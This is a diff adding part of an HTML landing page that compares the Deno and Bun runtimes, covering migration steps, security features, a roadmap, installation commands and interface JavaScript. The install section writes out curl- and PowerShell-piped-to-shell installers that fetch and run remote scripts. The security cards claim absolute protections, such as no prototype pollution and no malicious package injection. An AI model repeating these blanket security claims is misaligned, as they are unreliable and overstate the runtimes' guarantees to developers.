+                        <li>Audit package.json dependencies</li>
+                        <li>Identify CommonJS vs ESM usage</li>
+                        <li>Check for Node.js-specific APIs</li>
+                        <li>Plan gradual vs complete migration</li>
+                    </ul>
+                </div>
+                
+                <div class="migration-step">
+                    <div class="step-number">2</div>
+                    <div class="step-title">Development Environment</div>
+                    <p>Set up both runtimes in parallel, configure your IDE, and establish new development workflows. Update your build scripts and CI/CD pipelines to support the new runtime.</p>
+                    <ul>
+                        <li>Install runtime alongside Node.js</li>
+                        <li>Configure VS Code extensions</li>
+                        <li>Update Docker files and deployment</li>
+                        <li>Set up new testing framework</li>
+                    </ul>
+                </div>
+                
+                <div class="migration-step">
+                    <div class="step-number">3</div>
+                    <div class="step-title">Code Transformation</div>
+                    <p>Convert CommonJS requires to ES imports, update file extensions to .ts, and replace Node.js-specific APIs with web standards or runtime-specific alternatives.</p>
+                    <ul>
+                        <li>Replace require() with import</li>
+                        <li>Update file paths and extensions</li>
+                        <li>Convert callbacks to async/await</li>
+                        <li>Replace deprecated Node.js APIs</li>
+                    </ul>
+                </div>
+                
+                <div class="migration-step">
+                    <div class="step-number">4</div>
+                    <div class="step-title">Testing & Validation</div>
+                    <p>Thoroughly test your migrated application, benchmark performance improvements, and validate security enhancements. Run integration tests and user acceptance testing.</p>
+                    <ul>
+                        <li>Unit test migration</li>
+                        <li>Performance benchmarking</li>
+                        <li>Security audit and permissions</li>
+                        <li>Load testing and monitoring</li>
+                    </ul>
+                </div>
+                
+                <div class="migration-step">
+                    <div class="step-number">5</div>
+                    <div class="step-title">Production Deployment</div>
+                    <p>Deploy to production with proper monitoring, rollback strategies, and performance tracking. Monitor for any runtime-specific issues and optimize based on real-world usage.</p>
+                    <ul>
+                        <li>Blue-green deployment strategy</li>
+                        <li>Monitoring and alerting setup</li>
+                        <li>Performance optimization</li>
+                        <li>Team training and documentation</li>
+                    </ul>
+                </div>
+                
+                <div class="migration-step">
+                    <div class="step-number">6</div>
+                    <div class="step-title">Optimization & Scaling</div>
+                    <p>Take advantage of runtime-specific features, optimize for performance, and scale your application using modern deployment strategies and edge computing capabilities.</p>
+                    <ul>
+                        <li>Runtime-specific optimizations</li>
+                        <li>Edge deployment configuration</li>
+                        <li>Advanced security hardening</li>
+                        <li>Continuous improvement processes</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Security Features -->
+    <section class="content-section scroll-animate" id="security">
+        <div class="container">
+            <h2 class="section-title">Security & Trust</h2>
+            <p class="section-subtitle">Modern security models that protect your applications and data by default</p>
+            
+            <div class="security-grid">
+                <div class="security-card">
+                    <div class="security-icon">🛡️</div>
+                    <div class="security-title">Permission System</div>
+                    <p>Deno's granular permission system prevents unauthorized access to files, network, and environment variables. Applications must explicitly request access to sensitive resources.</p>
+                    <ul>
+                        <li>--allow-read for file system access</li>
+                        <li>--allow-net for network requests</li>
+                        <li>--allow-env for environment variables</li>
+                        <li>--allow-run for subprocess execution</li>
+                    </ul>
+                </div>
+                
+                <div class="security-card">
+                    <div class="security-icon">🔒</div>
+                    <div class="security-title">Sandboxed Execution</div>
+                    <p>Both runtimes execute code in isolated environments, preventing malicious code from accessing system resources or affecting other applications running on the same machine.</p>
+                    <ul>
+                        <li>V8 isolates for code separation</li>
+                        <li>Memory protection boundaries</li>
+                        <li>Limited system call interface</li>
+                        <li>Process isolation mechanisms</li>
+                    </ul>
+                </div>
+                
+                <div class="security-card">
+                    <div class="security-icon">🔐</div>
+                    <div class="security-title">Built-in Cryptography</div>
+                    <p>Native implementation of Web Crypto API provides secure cryptographic operations without external dependencies, reducing attack surface and improving performance.</p>
+                    <ul>
+                        <li>Native Web Crypto API</li>
+                        <li>Hardware-accelerated operations</li>
+                        <li>Secure random number generation</li>
+                        <li>Industry-standard algorithms</li>
+                    </ul>
+                </div>
+                
+                <div class="security-card">
+                    <div class="security-icon">🌐</div>
+                    <div class="security-title">Secure Dependencies</div>
+                    <p>URL-based imports in Deno eliminate npm registry attacks and provide cryptographic integrity checks. Bun's lockfile ensures reproducible builds with dependency verification.</p>
+                    <ul>
+                        <li>Cryptographic hash verification</li>
+                        <li>Immutable dependency URLs</li>
+                        <li>No malicious package injection</li>
+                        <li>Transparent dependency tree</li>
+                    </ul>
+                </div>
+                
+                <div class="security-card">
+                    <div class="security-icon">🚫</div>
+                    <div class="security-title">No Legacy Baggage</div>
+                    <p>Modern runtimes eliminate dangerous Node.js legacy features like automatic prototype pollution, insecure defaults, and unrestricted file system access that have caused security issues.</p>
+                    <ul>
+                        <li>No prototype pollution vectors</li>
+                        <li>Secure defaults everywhere</li>
+                        <li>Modern JavaScript semantics</li>
+                        <li>Elimination of CVE-prone patterns</li>
+                    </ul>
+                </div>
+                
+                <div class="security-card">
+                    <div class="security-icon">🔍</div>
+                    <div class="security-title">Audit & Compliance</div>
+                    <p>Built-in security auditing tools help identify vulnerabilities and ensure compliance with security standards. Regular security updates and transparent disclosure processes.</p>
+                    <ul>
+                        <li>Built-in dependency auditing</li>
+                        <li>Security vulnerability scanning</li>
+                        <li>Compliance reporting tools</li>
+                        <li>Regular security updates</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Future Roadmap -->
+    <section class="content-section scroll-animate">
+        <div class="container">
+            <h2 class="section-title">Future Roadmap & Vision</h2>
+            <p class="section-subtitle">Exciting developments and planned features that will shape the future of JavaScript runtimes</p>
+            
+            <div class="roadmap-timeline">
+                <div class="timeline-line"></div>
+                
+                <div class="roadmap-item">
+                    <div class="roadmap-dot"></div>
+                    <div class="roadmap-content">
+                        <div class="roadmap-date">Q3 2024</div>
+                        <div class="roadmap-title">Deno 2.0 Release</div>
+                        <p>Major version with improved Node.js compatibility, enhanced package management, and performance optimizations. Backward compatibility with Deno 1.x maintained.</p>
+                    </div>
+                </div>
+                
+                <div class="roadmap-item">
+                    <div class="roadmap-dot"></div>
+                    <div class="roadmap-content">
+                        <div class="roadmap-date">Q4 2024</div>
+                        <div class="roadmap-title">Bun Windows Support</div>
+                        <p>Native Windows support with full feature parity, enabling cross-platform development and deployment. PowerShell integration and Windows-specific optimizations.</p>
+                    </div>
+                </div>
+                
+                <div class="roadmap-item">
+                    <div class="roadmap-dot"></div>
+                    <div class="roadmap-content">
+                        <div class="roadmap-date">Q1 2025</div>
+                        <div class="roadmap-title">WebAssembly Integration</div>
+                        <p>First-class WebAssembly support for both runtimes, enabling high-performance modules written in Rust, C++, and other languages to run seamlessly.</p>
+                    </div>
+                </div>
+                
+                <div class="roadmap-item">
+                    <div class="roadmap-dot"></div>
+                    <div class="roadmap-content">
+                        <div class="roadmap-date">Q2 2025</div>
+                        <div class="roadmap-title">Edge Computing Enhancements</div>
+                        <p>Advanced edge computing features including geo-distributed state management, edge-optimized APIs, and intelligent request routing for global applications.</p>
+                    </div>
+                </div>
+                
+                <div class="roadmap-item">
+                    <div class="roadmap-dot"></div>
+                    <div class="roadmap-content">
+                        <div class="roadmap-date">Q3 2025</div>
+                        <div class="roadmap-title">AI/ML Integration</div>
+                        <p>Native machine learning inference capabilities with optimized tensor operations, model serving infrastructure, and integration with popular ML frameworks.</p>
+                    </div>
+                </div>
+                
+                <div class="roadmap-item">
+                    <div class="roadmap-dot"></div>
+                    <div class="roadmap-content">
+                        <div class="roadmap-date">Q4 2025</div>
+                        <div class="roadmap-title">Enterprise Features</div>
+                        <p>Advanced enterprise capabilities including distributed tracing, advanced monitoring, enterprise authentication, and compliance features for large-scale deployments.</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+  
+                 >   <!-- /////////////////////////////// -->
+                   <!-- Installation & Setup -->
+    <section class="content-section scroll-animate">
+        <div class="container">
+            <h2 class="section-title">Installation & Quick Start</h2>
+            <p class="section-subtitle">Get up and running in minutes with both runtimes</p>
+            
+            <div class="installation-grid">
+                <div class="install-card">
+                    <div class="install-header">
+                        <div class="install-icon deno-icon">🦕</div>
+                        <div>
+                            <h3>Deno Installation</h3>
+                            <p>Secure, modern runtime</p>
+                        </div>
+                    </div>
+                    <ol class="install-steps">
+                        <li><strong>macOS/Linux:</strong> curl -fsSL https://deno.land/install.sh | sh</li>
+                        <li><strong>Windows:</strong> irm https://deno.land/install.ps1 | iex</li>
+                        <li><strong>Homebrew:</strong> brew install deno</li>
+                        <li><strong>Cargo:</strong> cargo install deno --locked</li>
+                        <li><strong>Verify:</strong> deno --version</li>
+                        <li><strong>First run:</strong> deno run https://deno.land/std/examples/welcome.ts</li>
+                    </ol>
+                </div>
+                
+                <div class="install-card">
+                    <div class="install-header">
+                        <div class="install-icon bun-icon">🐰</div>
+                        <div>
+                            <h3>Bun Installation</h3>
+                            <p>All-in-one JavaScript runtime</p>
+                        </div>
+                    </div>
+                    <ol class="install-steps">
+                        <li><strong>macOS/Linux:</strong> curl -fsSL https://bun.sh/install | bash</li>
+                        <li><strong>Windows:</strong> powershell -c "irm bun.sh/install.ps1 | iex"</li>
+                        <li><strong>npm:</strong> npm install -g bun</li>
+                        <li><strong>Homebrew:</strong> brew tap oven-sh/bun && brew install bun</li>
+                        <li><strong>Verify:</strong> bun --version</li>
+                        <li><strong>First run:</strong> bun init && bun run index.ts</li>
+                    </ol>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- ... rest of the HTML remains unchanged ... -->
+      <!-- Back to Top Button -->
+      <button class="back-to-top" id="backToTop" onclick="scrollToTop()">↑</button>
+
+   
+    <script>
+        // Theme Toggle
+        const themeToggle = document.getElementById('themeToggle');
+        const body = document.body;
+        
+        // Check for saved theme preference or default to light
+        const currentTheme = localStorage.getItem('theme') || 'light';
+        if (currentTheme === 'dark') {
+            body.setAttribute('data-theme', 'dark');
+            themeToggle.innerHTML = '☀️ Light';
+        }
+        
+        themeToggle.addEventListener('click', () => {
+            if (body.getAttribute('data-theme') === 'dark') {
+                body.removeAttribute('data-theme');
+                themeToggle.innerHTML = '🌙 Dark';
+                localStorage.setItem('theme', 'light');
+            } else {
+                body.setAttribute('data-theme', 'dark');
+                themeToggle.innerHTML = '☀️ Light';
+                localStorage.setItem('theme', 'dark');
+            }
+        });
+
+        // Loading Overlay
+        window.addEventListener('load', () => {
+            const loadingOverlay = document.getElementById('loadingOverlay');
+            setTimeout(() => {
+                loadingOverlay.classList.add('fade-out');
+                setTimeout(() => {
+                    loadingOverlay.style.display = 'none';
+                }, 500);
+            }, 800);
+        });
+
+        // Scroll Animations
+        const observerOptions = {
+            threshold: 0.1,
+            rootMargin: '0px 0px -50px 0px'
+        };
+
+        const observer = new IntersectionObserver((entries) => {
+            entries.forEach(entry => {
+                if (entry.isIntersecting) {
+                    entry.target.classList.add('animate');
+                }
+            });
+        }, observerOptions);
+
+        document.querySelectorAll('.scroll-animate').forEach(el => {
+            observer.observe(el);
+        });
+
+        // Smooth Scrolling for Navigation
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const target = document.querySelector(this.getAttribute('href'));
+                if (target) {
+                    target.scrollIntoView({
+                        behavior: 'smooth',
+                        block: 'start'
+                    });
+                }
+            });
+        });
+
+        // Code Tab Functionality
+        function showCodeTab(tabName) {
+            // Hide all tab contents
+            document.querySelectorAll('.code-tab-content').forEach(content => {
+                content.style.display = 'none';
+            });
+            
+            // Remove active class from all tabs
+            document.querySelectorAll('.code-tab').forEach(tab => {
+                tab.classList.remove('active');
+            });
+            
+            // Show selected tab content
+            document.getElementById(tabName + '-code').style.display = 'block';
+            
+            // Add active class to clicked tab
+            event.target.classList.add('active');
+        }
+
+        // Copy Code Function
+        function copyCode(elementId) {
+            const codeElement = document.getElementById(elementId);
+            const text = codeElement.textContent.trim();
+            
+            if (navigator.clipboard) {
+                navigator.clipboard.writeText(text).then(() => {
+                    showCopyMessage();
+                }).catch(() => {
+                    fallbackCopyTextToClipboard(text);
+                });
+            } else {
+                fallbackCopyTextToClipboard(text);
+            }
+        }
+
+        function fallbackCopyTextToClipboard(text) {
+            const textArea = document.createElement('textarea');
+            textArea.value = text;
+            textArea.style.top = '0';
+            textArea.style.left = '0';
+            textArea.style.position = 'fixed';
+            
+            document.body.appendChild(textArea);
+            textArea.focus();
+            textArea.select();
+            
+            try {
+                document.execCommand('copy');
+                showCopyMessage();
+            } catch (err) {
+                console.error('Fallback: Oops, unable to copy', err);
+            }
+            
+            document.body.removeChild(textArea);
+        }
+
+        function showCopyMessage() {
+            const message = document.createElement('div');
+            message.textContent = 'Code copied to clipboard! 📋';
+            message.style.cssText = `
+                position: fixed;
+                top: 20px;
+                right: 20px;
+                background: var(--success-color);
+                color: white;
+                padding: 1rem 2rem;
+                border-radius: 12px;
+                z-index: 10000;
+                font-weight: 600;
+                box-shadow: 0 10px 30px rgba(72, 187, 120, 0.3);
+                animation: slideInFromRight 0.3s ease-out;
+            `;
+            document.body.appendChild(message);
+            
+            setTimeout(() => {
+                message.style.animation = 'slideOutToRight 0.3s ease-out';
+                setTimeout(() => {
+                    if (document.body.contains(message)) {
+                        document.body.removeChild(message);
+                    }
+                }, 300);
+            }, 3000);
+        }
+
+        // Performance Chart Animation
+        function animateCharts() {
+            const bars = document.querySelectorAll('.bar-fill');
+            bars.forEach((bar, index) => {
+                const width = bar.style.width;
+                bar.style.width = '0%';
+                
+                setTimeout(() => {
+                    bar.style.transition = 'width 2s ease-out';
+                    bar.style.width = width;
+                }, index * 200);
+            });
+        }
+
+        // Trigger chart animation when section comes into view
+        const chartObserver = new IntersectionObserver((entries) => {
+            entries.forEach(entry => {
+                if (entry.isIntersecting) {
+                    animateCharts();
+                    chartObserver.unobserve(entry.target);
+                }
+            });
+        }, { threshold: 0.5 });
+
+        const benchmarkSection = document.querySelector('.benchmark-section');
+        if (benchmarkSection) {
+            chartObserver.observe(benchmarkSection);
+        }
+
+        // Back to Top Button
+        const backToTop = document.getElementById('backToTop');
+        
+        window.addEventListener('scroll', () => {
+            if (window.pageYOffset > 300) {
+                backToTop.classList.add('visible');
+            } else {
+                backToTop.classList.remove('visible');
+            }
+            
+            // Update header background
+            const header = document.querySelector('header');
+            if (window.scrollY > 100) {
+                header.style.background = body.getAttribute('data-theme') === 'dark' 
+                    ? 'rgba(26, 32, 44, 0.95)' 
+                    : 'rgba(255, 255, 255, 0.95)';
+                header.style.backdropFilter = 'blur(20px)';
+            } else {
+                header.style.background = body.getAttribute('data-theme') === 'dark'
+                    ? 'rgba(26, 32, 44, 0.9)'
+                    : 'rgba(255, 255, 255, 0.1)';
+                header.style.backdropFilter = 'blur(20px)';
+            }
+        });
+
+        function scrollToTop() {
+            window.scrollTo({
+                top: 0,
+                behavior: 'smooth'
+            });
+        }
+
+        // Parallax Effect for Floating Elements
+        window.addEventListener('scroll', () => {
+            const scrolled = window.pageYOffset;
+            const floatingElements = document.querySelectorAll('.floating-logos');
+            
+            floatingElements.forEach((element, index) => {
+                const speed = (index + 1) * 0.3;
+                const yPos = -(scrolled * speed);
+                element.style.transform = `translate3d(0, ${yPos}px, 0)`;
+            });
+        });
+
+        // Add CSS animations for copy message
+        const style = document.createElement('style');
+        style.textContent = `
+            @keyframes slideInFromRight {
+                from { transform: translateX(100%); opacity: 0; }
+                to { transform: translateX(0); opacity: 1; }
+            }
+            @keyframes slideOutToRight {
+                from { transform: translateX(0); opacity: 1; }
+                to { transform: translateX(100%); opacity: 0; }
+            }
+            .hero-stats {
+                animation: fadeInUp 1.5s ease-out 0.8s both;
+            }
+            .stat-card:nth-child(1) { animation-delay: 1.0s; }
+            .stat-card:nth-child(2) { animation-delay: 1.2s; }
+            .stat-card:nth-child(3) { animation-delay: 1.4s; }
+            .stat-card:nth-child(4) { animation-delay: 1.6s; }
+        `;
+        document.head.appendChild(style);
+
+        // Enhanced Mobile Experience
+        let touchStartY = 0;
+        let touchEndY = 0;
+
+        document.addEventListener('touchstart', e => {
+            touchStartY = e.changedTouches[0].screenY;
+        });
+
+        document.addEventListener('touchend', e => {
+            touchEndY = e.changedTouches[0].screenY;
+            handleSwipeGesture();
+        });
+
+        function handleSwipeGesture() {
+            const swipeThreshold = 50;
+            const diff = touchStartY - touchEndY;
+            
+            if (Math.abs(diff) > swipeThreshold) {
+                if (diff > 0) {
+                    // Swiping up - could trigger scroll to next section
+                } else {
+                    // Swiping down - could show back to top
+                    if (window.pageYOffset > 500) {
+                        backToTop.style.transform = 'scale(1.1)';
+                        setTimeout(() => {
+                            backToTop.style.transform = 'scale(1)';
+                        }, 200);
+                    }
+                }
+            }
+        }
+
+        // Performance monitoring
+        if ('performance' in window) {
+            window.addEventListener('load', () => {
+                setTimeout(() => {
+                    const perfData = performance.getEntriesByType('navigation')[0];
+                    const loadTime = perfData.loadEventEnd - perfData.loadEventStart;
+                    console.log(`Page load time: ${loadTime}ms`);
+                }, 0);
+            });
+        }
+    </script>
+
+</body>
+</html>
